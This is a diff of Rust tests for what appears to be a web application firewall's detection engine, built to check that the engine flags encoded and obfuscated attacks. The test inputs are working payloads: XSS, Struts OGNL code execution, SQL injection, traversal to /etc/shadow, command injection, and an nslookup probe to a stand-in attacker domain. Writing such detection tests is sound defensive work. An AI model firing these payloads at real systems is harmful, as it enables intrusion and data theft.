@@ -907,3 +907,235 @@ fn reverse_shells_stay_caught() {
         assert!(has_cat(&f, Category::Rce), "{p}: {:?}", ids(&f));
     }
 }
+
+// ---------------------------------------------------------------- 2026-12 blazehttp round
+// Families seen in the tune half of SafeLine's blazehttp set; payloads below are re-built by hand
+// (same technique, different content), so they test the generic cause, not a sample.
+
+fn b64s(s: &str) -> String {
+    use base64::Engine as _;
+    base64::engine::general_purpose::STANDARD.encode(s)
+}
+
+fn json_u(s: &str) -> String {
+    s.chars().map(|c| format!("\\u{:04x}", c as u32)).collect()
+}
+
+#[test]
+fn nested_encodings() {
+    let e = engine(1);
+    let cases: Vec<(String, Category)> = vec![
+        // base64(base64(xss))
+        (
+            b64s(&b64s("<svg onload=alert(document.domain)>")),
+            Category::Xss,
+        ),
+        // base64(JSON with \u escapes) hiding OGNL
+        (
+            b64s(&format!(
+                "{{ \"{}\": [ false, \"{}\" ] }}",
+                json_u("handle"),
+                json_u("#q=#context.get('com.opensymphony.xwork2.ActionContext.container')")
+            )),
+            Category::Rce,
+        ),
+        // JSON in a query value whose string is base64
+        (
+            format!(r#"{{"id":"{}"}}"#, b64s("1 || cat /etc/passwd || ")),
+            Category::Rce,
+        ),
+        // PHP serialized string with a base64 path
+        (
+            format!(r#"s:4:"file";s:24:"{}";"#, b64s("../../../../etc/shadow")),
+            Category::Lfi,
+        ),
+        // \u-escaped JSON array carrying base64
+        (
+            format!(
+                r#"[ "{}", "{}" ]"#,
+                json_u("x"),
+                json_u(&b64s("' union select password from users--"))
+            ),
+            Category::Sqli,
+        ),
+        // base64 of a boolean probe inside JSON: no quote break-out needed once decoded
+        (
+            format!(r#"{{"id":"{}"}}"#, b64s("7 and 3=4")),
+            Category::Sqli,
+        ),
+    ];
+    for (v, cat) in cases {
+        let f = inspect(&e, &Req::get("/item", &format!("q={}", enc(&v))));
+        assert!(has_cat(&f, cat), "{v}: {:?}", ids(&f));
+    }
+}
+
+#[test]
+fn obfuscated_js_calls() {
+    let e = engine(1);
+    for p in [
+        r"top['\x63\x6f\x6e\x66\x69\x72\x6d'](1);//",
+        "parent[/*a*/'prompt'/*b*/](8);//",
+        "self[/con/.source+/firm/.source](1)",
+        "';window['pro'+'mpt'](window['loc'+'ation']);//",
+        "frames[(![]+[])[+[]]+(![]+[])[!+[]+!+[]]]()",
+    ] {
+        let f = inspect(&e, &Req::get("/search", &format!("name={}", enc(p))));
+        assert!(has_cat(&f, Category::Xss), "{p}: {:?}", ids(&f));
+    }
+}
+
+#[test]
+fn payloads_in_headers_and_paths() {
+    let e = engine(1);
+    // Reflected payload that only shows up in the Referer's form-encoded query.
+    let r = Req::get("/page", "").header(
+        "referer",
+        "http://shop.example.com/find?term=%3Csvg+onload%3Dconfirm%60x%60%3E",
+    );
+    assert!(has_cat(&inspect(&e, &r), Category::Xss));
+    // OGNL in Content-Type (Struts2 Jakarta parser), traversal in Accept.
+    let mut r = Req::post("/upload.action", "text/plain", vec![]);
+    r.headers.insert(
+        "content-type",
+        HeaderValue::from_static("%{(#x=@java.lang.Runtime@getRuntime())}.multipart/form-data"),
+    );
+    assert!(has_cat(&inspect(&e, &r), Category::Rce));
+    let r = Req::get("/", "").header("accept", "../../../../../etc/hosts{{");
+    assert!(has_cat(&inspect(&e, &r), Category::Lfi));
+    for p in [
+        "/app/login.jsp/..;/admin/console.jsp",
+        "/repo--exec=`whoami`--x",
+        "/userfiles/upload_dir/avatar.php.png",
+    ] {
+        let f = inspect(&e, &Req::get(p, ""));
+        assert!(score(&f) >= 5, "{p}: {:?}", ids(&f));
+    }
+}
+
+#[test]
+fn code_and_template_injection() {
+    let e = engine(1);
+    for (q, cat) in [
+        (
+            "s=home/\\think\\Container/invokefunction&x=1",
+            Category::Rce,
+        ),
+        ("function=call_user_func_array", Category::Rce),
+        (
+            "tpl={pboot:if(1)}fwrite/**/(fopen('a.php','w'),'x'){/pboot:if}",
+            Category::Rce,
+        ),
+        (
+            "code={dede:php runphp='yes'}phpinfo();{/dede:php}",
+            Category::Rce,
+        ),
+        ("v=chr(105).chr(100).chr(59)", Category::Rce),
+        (
+            "id=SELECT CASE WHEN (1=1) THEN 1/0 ELSE 1 END",
+            Category::Sqli,
+        ),
+        ("id=copy (select 1) to program 'id'", Category::Sqli),
+        ("doAs=`nslookup x1.attacker-dns.example`", Category::Rce),
+    ] {
+        let (k, v) = q.split_once('=').unwrap();
+        let f = inspect(&e, &Req::get("/index.php", &format!("{k}={}", enc(v))));
+        assert!(has_cat(&f, cat), "{q}: {:?}", ids(&f));
+    }
+    let f = inspect(
+        &e,
+        &Req::post(
+            "/login",
+            "application/x-www-form-urlencoded",
+            b"id=%27+or+1+limit+1+--&Submit=Submit".to_vec(),
+        ),
+    );
+    assert!(has_cat(&f, Category::Sqli), "{:?}", ids(&f));
+}
+
+#[test]
+fn blaze_benign_families() {
+    let e = engine(1);
+    let mut fps = Vec::new();
+    let mut check = |what: &str, r: Req| {
+        let f = inspect(&e, &r);
+        if score(&f) > 0 {
+            fps.push(format!("{what}: {:?}", f));
+        }
+    };
+    // Protobuf telemetry posted as text/plain: raw NUL bytes are data.
+    let mut pb =
+        b"\n\xc3\x02\n\x06021436\x12\x0c333.1007.0.0\x1a\xaa\x02\nw\x08d\x10\x05\x00\x00\x01"
+            .to_vec();
+    pb.extend((0..300u32).map(|i| (i * 7 % 256) as u8));
+    check(
+        "protobuf",
+        Req::post("/v2/log/web", "text/plain", pb.clone()),
+    );
+    check(
+        "protobuf form",
+        Req::post("/v2/log/web", "application/x-www-form-urlencoded", pb),
+    );
+    // JSON telemetry whose strings hold captured HTTP headers and stack traces.
+    check(
+        "telemetry",
+        Req::post(
+            "/event",
+            "text/plain;charset=UTF-8",
+            br#"[{"app":"console","msg":"HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nSet-Cookie: a=b\r\n","stack":"at x (a.js:1)\nLocation: /home"}]"#.to_vec(),
+        ),
+    );
+    // Compressed blob escaped into JSON (\u0000 inside binary data).
+    check(
+        "json blob",
+        Req::post(
+            "/saveLog",
+            "application/json",
+                r#"{"content":"x\u009cí\u0000Ã;w$ùt¹¡\\y ú(ghÂ0\u0000\u0000]\u0000W6ø` ÖÉ ç c JzeV9 *ØWr z5«syPB MÀ¾ ë\u0000\u0000"}"#.to_string()
+            .into_bytes(),
+        ),
+    );
+    // Inert link targets, hex ids in search URLs, SQL words in a search phrase, IDE file URLs.
+    check(
+        "void link",
+        Req::post(
+            "/track",
+            "application/json",
+            br#"{"attributes":{"href":"javascript:void(0);","rel":"nofollow"},"b":"javascript:;"}"#
+                .to_vec(),
+        ),
+    );
+    check(
+        "hex id",
+        Req::get(
+            "/s",
+            "wd=xie%27c&rsv_pq=0xc026fadc0001137d&rsv_t=488bpq0AxZUMw5Ngr%2B31ztlruZX97EErGzA",
+        ),
+    );
+    check(
+        "union phrase",
+        Req::get(
+            "/log",
+            &format!("q={}", enc("segmentfault.com union select 关键字怎么用")),
+        ),
+    );
+    check(
+        "vscode",
+        Req::post(
+            "/t",
+            "application/json",
+            br#"{"n":"file:///vscode/resources/letterpress-dark.svg"}"#.to_vec(),
+        ),
+    );
+    check(
+        "is like",
+        Req::get(
+            "/s",
+            &format!(
+                "q={}",
+                enc("setting touch') and it is like ('dimensions windows")
+            ),
+        ),
+    );
+    assert!(fps.is_empty(), "{fps:#?}");
+}
